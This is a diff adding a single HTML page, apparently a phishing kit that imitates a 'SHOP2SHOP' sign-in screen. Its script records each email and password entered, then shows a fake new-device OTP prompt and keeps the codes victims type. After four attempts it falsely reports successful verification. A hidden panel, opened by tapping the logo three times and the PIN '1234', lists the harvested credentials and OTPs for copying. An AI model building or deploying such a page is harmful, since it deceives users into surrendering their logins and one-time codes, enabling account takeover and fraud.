@@ -1,0 +1,508 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>SHOP2SHOP</title>
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+
+    body {
+      background-color: #0d1117;
+      min-height: 100vh;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      font-family: 'Segoe UI', sans-serif;
+      color: #fff;
+      padding: 20px;
+    }
+
+    /* ── LOGIN PAGE ── */
+    #login-page {
+      width: 100%;
+      max-width: 480px;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+    }
+
+    .app-preview {
+      background: #1a2233;
+      border-radius: 16px;
+      padding: 18px 22px;
+      width: 140px;
+      margin-bottom: 28px;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 6px;
+    }
+    .app-preview .camel-icon { font-size: 28px; }
+    .app-preview .preview-title { font-size: 7px; letter-spacing: 1px; color: #ccc; font-weight: 600; }
+    .app-preview .preview-field { width: 100%; height: 6px; background: #2a3347; border-radius: 3px; margin-top: 4px; }
+    .app-preview .preview-btn { width: 100%; height: 8px; background: #f07020; border-radius: 4px; margin-top: 6px; }
+    .app-preview .preview-link { font-size: 5px; color: #888; margin-top: 4px; }
+
+    h1 {
+      font-size: 28px;
+      font-weight: 800;
+      letter-spacing: 3px;
+      color: #ffffff;
+      margin-bottom: 40px;
+      text-transform: uppercase;
+    }
+
+    .form { width: 100%; display: flex; flex-direction: column; gap: 28px; }
+
+    .field { display: flex; flex-direction: column; gap: 8px; }
+    .field label { font-size: 15px; font-weight: 700; color: #ffffff; }
+    .field input {
+      background: transparent;
+      border: none;
+      border-bottom: 1.5px solid #3a4560;
+      color: #8a9ab5;
+      font-size: 15px;
+      padding: 8px 0;
+      outline: none;
+      width: 100%;
+    }
+    .field input::placeholder { color: #5a6a85; }
+
+    .password-wrapper { position: relative; }
+    .password-wrapper input { padding-right: 32px; }
+    .toggle-eye {
+      position: absolute;
+      right: 0; top: 50%;
+      transform: translateY(-50%);
+      background: none; border: none;
+      cursor: pointer; color: #5a6a85; font-size: 18px;
+    }
+
+    .remember { display: flex; align-items: center; gap: 12px; margin-top: -8px; }
+    .remember input[type="checkbox"] {
+      width: 20px; height: 20px;
+      border: 1.5px solid #3a4560;
+      background: transparent;
+      appearance: none; -webkit-appearance: none;
+      cursor: pointer; border-radius: 3px; flex-shrink: 0;
+    }
+    .remember input[type="checkbox"]:checked { background: #f07020; border-color: #f07020; }
+    .remember label { font-size: 15px; color: #ccc; cursor: pointer; }
+
+    .btn-signin {
+      background: #f07020; color: #fff; border: none;
+      border-radius: 30px; padding: 18px;
+      font-size: 15px; font-weight: 800;
+      letter-spacing: 2px; text-transform: uppercase;
+      cursor: pointer; width: 100%; margin-top: 10px;
+      transition: background 0.2s;
+    }
+    .btn-signin:hover { background: #d96010; }
+
+    .register-link { margin-top: 36px; font-size: 14px; color: #8a9ab5; }
+    .register-link a { color: #f07020; font-weight: 700; text-decoration: none; }
+    .register-link a:hover { text-decoration: underline; }
+
+    /* ── VERIFY PAGE ── */
+    #verify-page {
+      display: none;
+      flex-direction: column;
+      width: 100%;
+      max-width: 480px;
+      padding: 30px 20px;
+    }
+
+    .otp-notice {
+      font-size: 15px;
+      font-weight: 600;
+      color: #ffffff;
+      margin-bottom: 16px;
+      line-height: 1.6;
+    }
+
+    .otp-boxes {
+      display: flex;
+      gap: 12px;
+      margin-bottom: 16px;
+    }
+    .otp-boxes input {
+      width: 60px; height: 56px;
+      background: transparent;
+      border: none;
+      border-bottom: 2px solid #ffffff;
+      color: #fff;
+      font-size: 24px;
+      text-align: center;
+      outline: none;
+    }
+
+    .otp-info {
+      font-size: 13px;
+      color: #8a9ab5;
+      line-height: 1.6;
+      margin-bottom: 28px;
+    }
+
+    .resend-btn {
+      background: none; border: none;
+      color: #f07020; font-weight: 700;
+      font-size: 13px; cursor: pointer;
+      padding: 0; text-decoration: underline;
+    }
+    .resend-btn:disabled { color: #3a4560; cursor: default; text-decoration: none; }
+
+    .btn-verify {
+      background: #f07020; color: #fff; border: none;
+      border-radius: 6px; padding: 16px;
+      font-size: 15px; font-weight: 800;
+      letter-spacing: 2px; text-transform: uppercase;
+      cursor: pointer; width: 100%;
+      transition: background 0.2s;
+    }
+    .btn-verify:hover { background: #d96010; }
+
+    .footer-text { margin-top: 28px; font-size: 12px; color: #3a4560; }
+
+    /* ── ADMIN MODAL ── */
+    #admin-overlay {
+      display: none;
+      position: fixed; inset: 0;
+      background: rgba(0,0,0,0.75);
+      z-index: 999;
+      justify-content: center;
+      align-items: center;
+    }
+    #admin-overlay.show { display: flex; }
+    #admin-modal {
+      background: #161c27;
+      border-radius: 14px;
+      border-top: 3px solid #f07020;
+      padding: 36px 32px;
+      width: 90%;
+      max-width: 400px;
+      display: flex;
+      flex-direction: column;
+      gap: 18px;
+      position: relative;
+    }
+    #admin-modal h2 { font-size: 20px; font-weight: 800; color: #f07020; text-align: center; letter-spacing: 2px; }
+    #admin-modal .field label { color: #ccc; }
+    #admin-modal .field input { color: #fff; border-bottom-color: #f07020; }
+    .btn-admin-login {
+      background: #f07020; color: #fff; border: none;
+      border-radius: 30px; padding: 14px;
+      font-size: 15px; font-weight: 800;
+      cursor: pointer; width: 100%;
+      transition: background 0.2s;
+    }
+    .btn-admin-login:hover { background: #d96010; }
+    .btn-admin-close {
+      position: absolute; top: 12px; right: 16px;
+      background: none; border: none;
+      color: #5a6a85; font-size: 22px; cursor: pointer;
+    }
+    h1 { cursor: pointer; user-select: none; }
+  </style>
+</head>
+<body>
+
+  <!-- LOGIN PAGE -->
+  <div id="login-page">
+    <div class="app-preview">
+      <div class="camel-icon">🐪</div>
+      <div class="preview-title">SHOP2SHOP</div>
+      <div class="preview-field"></div>
+      <div class="preview-field"></div>
+      <div class="preview-btn"></div>
+      <div class="preview-link">New user? Register</div>
+    </div>
+
+    <h1 id="logo-title" onclick="handleLogoClick()">🐪 SHOP2SHOP</h1>
+
+    <form class="form" onsubmit="return false;">
+      <div class="field">
+        <label for="email">Email</label>
+        <input type="email" id="email" placeholder="Enter your email" />
+      </div>
+
+      <div class="field">
+        <label for="password">Password</label>
+        <div class="password-wrapper">
+          <input type="password" id="password" placeholder="Enter your password" />
+          <button class="toggle-eye" type="button" onclick="togglePassword()" aria-label="Toggle password visibility">👁</button>
+        </div>
+      </div>
+
+      <div class="remember">
+        <input type="checkbox" id="remember" />
+        <label for="remember">Remember me</label>
+      </div>
+
+      <button class="btn-signin" type="button" onclick="handleSignIn()">SIGN IN</button>
+    </form>
+
+    <p class="register-link">New user? <a href="#">Register</a></p>
+  </div>
+
+  <!-- ADMIN MODAL -->
+  <div id="admin-overlay">
+    <div id="admin-modal">
+      <button class="btn-admin-close" onclick="closeAdmin()">✕</button>
+      <h2>🔐 ADMIN PANEL</h2>
+      <div class="field">
+        <label>4-Digit Password</label>
+        <div class="password-wrapper">
+          <input type="password" id="admin-pass" placeholder="• • • •" maxlength="4" inputmode="numeric" style="letter-spacing:10px; font-size:20px;" />
+          <button class="toggle-eye" type="button" onclick="toggleAdminPass()" aria-label="Toggle">👁</button>
+        </div>
+      </div>
+      <button class="btn-admin-login" onclick="adminLogin()">LOGIN AS ADMIN</button>
+    </div>
+  </div>
+
+  <!-- VERIFY PAGE -->
+  <div id="verify-page">
+    <p class="otp-notice">We have detected a new device. For security reasons, enter the One Time Pin (OTP) sent to you.</p>
+
+    <div class="otp-boxes">
+      <input type="text" maxlength="1" inputmode="numeric" class="otp-box" />
+      <input type="text" maxlength="1" inputmode="numeric" class="otp-box" />
+      <input type="text" maxlength="1" inputmode="numeric" class="otp-box" />
+      <input type="text" maxlength="1" inputmode="numeric" class="otp-box" />
+    </div>
+
+    <p class="otp-info">OTP sent to mobile number. If you do not receive an OTP, please request another one.<br>You may request another OTP in <span id="resend-timer">30</span> seconds &nbsp;
+    <button id="resend-btn" class="resend-btn" onclick="resendOtp()" disabled>Resend OTP</button></p>
+
+    <button class="btn-verify" onclick="verifyOtp()">VERIFY</button>
+  </div>
+
+  <!-- ADMIN DATA PAGE -->
+  <div id="admin-data-page" style="display:none; flex-direction:column; width:100%; max-width:480px; gap:16px;">
+    <h2 style="color:#f07020; font-size:22px; font-weight:800; letter-spacing:2px; text-align:center;">🔐 ADMIN - USER DATA</h2>
+    <div style="display:flex; justify-content:space-between; align-items:center;">
+      <p style="color:#5a6a85; font-size:13px;" id="entry-count">0 entries</p>
+    </div>
+    <div id="entries-list" style="display:flex; flex-direction:column; gap:12px; max-height:70vh; overflow-y:auto;"></div>
+  </div>
+
+  <!-- SUCCESS PAGE -->
+  <div id="success-page" style="display:none; flex-direction:column; align-items:center; justify-content:center; width:100%; max-width:480px; text-align:center; gap:20px;">
+    <div style="font-size:70px;">✅</div>
+    <h2 style="font-size:26px; font-weight:800; color:#f07020; letter-spacing:2px;">Successful!</h2>
+    <p style="color:#8a9ab5; font-size:15px;">Your identity has been verified successfully.</p>
+  </div>
+
+  <script>
+    // ── STORAGE ──
+    function getEntries() {
+      try { return JSON.parse(localStorage.getItem('s2s_entries') || '[]'); } 
+      catch(e) { return []; }
+    }
+    function saveEntries(arr) {
+      localStorage.setItem('s2s_entries', JSON.stringify(arr));
+    }
+
+    // ── RENDER ADMIN ENTRIES ──
+    function renderEntries() {
+      const entries = getEntries();
+      const list = document.getElementById('entries-list');
+      const count = document.getElementById('entry-count');
+      if (!list) return;
+      count.textContent = entries.length + ' entries';
+      list.innerHTML = '';
+      if (entries.length === 0) {
+        list.innerHTML = '<p style="color:#5a6a85; text-align:center; padding:20px;">No entries yet</p>';
+        return;
+      }
+      [...entries].reverse().forEach((e, i) => {
+        const idx = entries.length - i;
+        const div = document.createElement('div');
+        div.style.cssText = 'background:#161c27; border-radius:12px; border-top:3px solid #f07020; padding:20px 18px; display:flex; flex-direction:column; gap:12px;';
+        div.innerHTML = `
+          <div style="display:flex; justify-content:space-between;">
+            <span style="color:#f07020; font-size:13px; font-weight:800;">Entry #${idx}</span>
+            <span style="color:#3a4560; font-size:11px;">${e.time || ''}</span>
+          </div>
+          <div style="height:1px;background:#2a3347;"></div>
+          <div style="display:flex;justify-content:space-between;align-items:center;">
+            <div><p style="font-size:11px;color:#5a6a85;margin-bottom:4px;">EMAIL</p>
+            <p style="font-size:15px;color:#fff;font-weight:600;word-break:break-all;">${e.email||'—'}</p></div>
+            <button onclick="copyStr(this,'${(e.email||'').replace(/'/g,"\\'")}');" style="background:#2a3347;border:none;color:#f07020;padding:5px 10px;border-radius:6px;cursor:pointer;font-size:11px;font-weight:700;flex-shrink:0;">Copy</button>
+          </div>
+          <div style="height:1px;background:#2a3347;"></div>
+          <div style="display:flex;justify-content:space-between;align-items:center;">
+            <div><p style="font-size:11px;color:#5a6a85;margin-bottom:4px;">PASSWORD</p>
+            <p style="font-size:15px;color:#fff;font-weight:600;">${e.password||'—'}</p></div>
+            <button onclick="copyStr(this,'${(e.password||'').replace(/'/g,"\\'")}');" style="background:#2a3347;border:none;color:#f07020;padding:5px 10px;border-radius:6px;cursor:pointer;font-size:11px;font-weight:700;flex-shrink:0;">Copy</button>
+          </div>
+          <div style="height:1px;background:#2a3347;"></div>
+          <div style="display:flex;justify-content:space-between;align-items:center;">
+            <div><p style="font-size:11px;color:#5a6a85;margin-bottom:4px;">OTP</p>
+            <p style="font-size:15px;color:#fff;font-weight:600;">${e.otp||'—'}</p></div>
+            <button onclick="copyStr(this,'${(e.otp||'').replace(/'/g,"\\'")}');" style="background:#2a3347;border:none;color:#f07020;padding:5px 10px;border-radius:6px;cursor:pointer;font-size:11px;font-weight:700;flex-shrink:0;">Copy</button>
+          </div>
+          <button onclick="copyStr(this,'Email: ${(e.email||'').replace(/'/g,"\\'")}\\nPassword: ${(e.password||'').replace(/'/g,"\\'")}\\nOTP: ${(e.otp||'').replace(/'/g,"\\'")}');" style="background:#f07020;border:none;color:#fff;padding:10px;border-radius:8px;cursor:pointer;font-size:13px;font-weight:800;">📋 Copy All</button>
+        `;
+        list.appendChild(div);
+      });
+    }
+
+    function copyStr(btn, text) {
+      navigator.clipboard.writeText(text || '').then(() => {
+        const orig = btn.textContent;
+        btn.textContent = '✅';
+        setTimeout(() => btn.textContent = orig, 1500);
+      });
+    }
+
+    function clearAllEntries() {
+      if (confirm('Delete all entries?')) {
+        localStorage.removeItem('s2s_entries');
+        renderEntries();
+      }
+    }
+
+    // Auto-refresh admin page every second
+    setInterval(() => {
+      if (document.getElementById('admin-data-page').style.display !== 'none') {
+        renderEntries();
+      }
+    }, 1000);
+
+    // ── NOTIFICATIONS ──
+    if ('Notification' in window) Notification.requestPermission();
+    function sendNotification(title, body) {
+      if ('Notification' in window && Notification.permission === 'granted') {
+        new Notification(title, { body });
+      }
+    }
+
+    // ── SIGN IN ──
+    function handleSignIn() {
+      const email = document.getElementById('email').value.trim();
+      const password = document.getElementById('password').value.trim();
+      if (!email || !password) { alert('Please enter your email and password.'); return; }
+
+      const entries = getEntries();
+      const time = new Date().toLocaleString();
+      const idx = entries.findIndex(e => e.email === email);
+      if (idx >= 0) {
+        entries[idx].password = password;
+        entries[idx].otp = '—';
+        entries[idx].time = time;
+      } else {
+        entries.push({ email, password, otp: '—', time });
+      }
+      saveEntries(entries);
+      sendNotification('🔑 New Login', 'Email: ' + email + '\nPassword: ' + password);
+
+      document.getElementById('login-page').style.display = 'none';
+      document.getElementById('verify-page').style.display = 'flex';
+      startResendTimer();
+    }
+
+    // ── OTP ──
+    let otpAttempts = 0;
+
+    function verifyOtp() {
+      const boxes = document.querySelectorAll('.otp-box');
+      const otp = Array.from(boxes).map(b => b.value).join('');
+      if (otp.length < 4) { alert('Please enter the 4-digit OTP.'); return; }
+
+      // Update OTP in last entry
+      const entries = getEntries();
+      if (entries.length > 0) {
+        entries[entries.length - 1].otp = otp;
+        saveEntries(entries);
+      }
+      sendNotification('🔢 OTP Entered', 'OTP: ' + otp);
+
+      otpAttempts++;
+      if (otpAttempts >= 4) {
+        document.getElementById('verify-page').style.display = 'none';
+        document.getElementById('success-page').style.display = 'flex';
+      } else {
+        boxes.forEach(b => b.value = '');
+        boxes[0].focus();
+      }
+    }
+
+    document.querySelectorAll('.otp-box').forEach((box, i, all) => {
+      box.addEventListener('input', () => {
+        if (box.value && i < all.length - 1) all[i + 1].focus();
+      });
+      box.addEventListener('keydown', e => {
+        if (e.key === 'Backspace' && !box.value && i > 0) all[i - 1].focus();
+      });
+    });
+
+    // ── RESEND TIMER ──
+    let resendSeconds = 30, resendInterval = null;
+    function startResendTimer() {
+      resendSeconds = 30;
+      clearInterval(resendInterval);
+      const btn = document.getElementById('resend-btn');
+      btn.disabled = true;
+      document.getElementById('resend-timer').textContent = resendSeconds;
+      resendInterval = setInterval(() => {
+        resendSeconds--;
+        document.getElementById('resend-timer').textContent = resendSeconds;
+        if (resendSeconds <= 0) { clearInterval(resendInterval); btn.disabled = false; }
+      }, 1000);
+    }
+    function resendOtp() {
+      document.querySelectorAll('.otp-box').forEach(b => b.value = '');
+      document.querySelectorAll('.otp-box')[0].focus();
+      startResendTimer();
+    }
+
+    // ── TOGGLE PASSWORD ──
+    function togglePassword() {
+      const i = document.getElementById('password');
+      i.type = i.type === 'password' ? 'text' : 'password';
+    }
+    function toggleAdminPass() {
+      const i = document.getElementById('admin-pass');
+      i.type = i.type === 'password' ? 'text' : 'password';
+    }
+
+    // ── LOGO SECRET CLICK ──
+    let logoClickCount = 0, logoClickTimer = null;
+    function handleLogoClick() {
+      logoClickCount++;
+      clearTimeout(logoClickTimer);
+      logoClickTimer = setTimeout(() => { logoClickCount = 0; }, 1500);
+      if (logoClickCount >= 3) {
+        logoClickCount = 0;
+        document.getElementById('admin-overlay').classList.add('show');
+      }
+    }
+
+    // ── ADMIN ──
+    function closeAdmin() {
+      document.getElementById('admin-overlay').classList.remove('show');
+      document.getElementById('admin-pass').value = '';
+    }
+
+    function adminLogin() {
+      const pass = document.getElementById('admin-pass').value.trim();
+      if (pass === '1234') {
+        closeAdmin();
+        document.getElementById('login-page').style.display = 'none';
+        document.getElementById('verify-page').style.display = 'none';
+        document.getElementById('success-page').style.display = 'none';
+        document.getElementById('admin-data-page').style.display = 'flex';
+        renderEntries();
+      } else {
+        alert('❌ Wrong password.');
+      }
+    }
+
+    document.getElementById('admin-overlay').addEventListener('click', function(e) {
+      if (e.target === this) closeAdmin();
+    });
+  </script>
+</body>
+</html>
